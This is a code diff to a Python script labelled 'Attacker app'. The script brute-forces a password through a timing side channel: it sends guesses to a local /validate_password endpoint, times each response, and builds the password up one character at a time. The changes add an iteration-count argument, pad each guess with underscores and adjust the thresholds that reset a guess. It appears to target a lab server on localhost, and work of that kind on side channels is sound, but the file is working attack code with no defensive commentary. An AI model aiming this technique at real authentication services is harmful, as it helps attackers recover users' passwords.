@@ -2,8 +2,16 @@ import time
 from numpy import mean
 import requests 
 import random
+import argparse
 
 URL = "http://127.0.0.1:5000/validate_password"
+
+
+parser = argparse.ArgumentParser(description='Attacker app')
+parser.add_argument('--iter', action="store", dest='iter', default=3)
+args = parser.parse_args()
+
+ITER = int(args.iter)
 
 reference_time = []
 for i in range(1,10):
@@ -26,10 +34,13 @@ last_run_mean_time = 0
 all_runs_mean_times = []
 
 
+
+
+
 while True:
-    for i in range(0, 5):
+    for i in range(0, ITER):
         for char_index in range(0, len(char_list)):
-            brutforce_password = validated_chars + char_list[char_index]
+            brutforce_password = validated_chars + char_list[char_index] + "_" * (len(validated_chars) + 1)
             time_start = time.perf_counter_ns()
             response = requests.post(URL, json={"user_input": brutforce_password})
             time_end = time.perf_counter_ns()
@@ -57,10 +68,10 @@ while True:
         validated_chars = validated_chars[:-2]
         last_run_mean_time = run_mean_time = 0
         print(f"Mean time did not increase, resetting to {validated_chars}") 
-    elif len(all_runs_mean_times) > 10 and all_runs_mean_times[-10] * 0.99 < all_runs_mean_times[-1]:
+    elif len(all_runs_mean_times) > 6 and all_runs_mean_times[-6] * 0.99 < all_runs_mean_times[-1]:
         validated_chars = ""
         print(f"Mean time decreased significantly, resetting.")
-        all_runs_mean_times = all_runs_mean_times[:-10]
+        all_runs_mean_times = all_runs_mean_times[:-6]
     else:
         last_run_mean_time = run_mean_time
         char_time_index = {char: [] for char in char_list}
